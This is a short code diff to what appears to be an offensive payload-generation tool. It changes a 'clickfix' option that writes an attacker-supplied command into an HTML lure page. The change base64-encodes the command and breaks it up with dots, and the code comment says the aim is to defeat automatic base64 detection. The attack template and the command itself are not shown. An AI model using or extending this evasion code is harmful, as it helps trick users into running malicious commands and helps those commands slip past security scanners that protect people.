@@ -1,4 +1,5 @@
 from argparse import ArgumentParser
+import base64
 import os
 import sys
 import struct
@@ -29,7 +30,11 @@ def read_input_file(args) -> tuple[bytes,str]:
         if args.clickfix:
             with open(CLICKFIX_TEMPLATE, "rb") as f:
                 clickfix_html = f.read().decode()
-            clickfix_html = clickfix_html.replace("xPAYLOADx", args.clickfix)
+            # Base64 encode the command for slight additional obfuscation and throw in some dots to break automatic base64 detection
+            clickfix_command_encoded = base64.b64encode(args.clickfix.encode()).decode()
+            clickfix_command_encoded = '.'.join(clickfix_command_encoded[i:i+15] for i in range(0, len(clickfix_command_encoded), 15))
+
+            clickfix_html = clickfix_html.replace("xPAYLOAD_ENCODEDx", clickfix_command_encoded)
             clickfix_html_bytes = clickfix_html.encode()
             if args.input:
                 with open(args.input, "rb") as f:
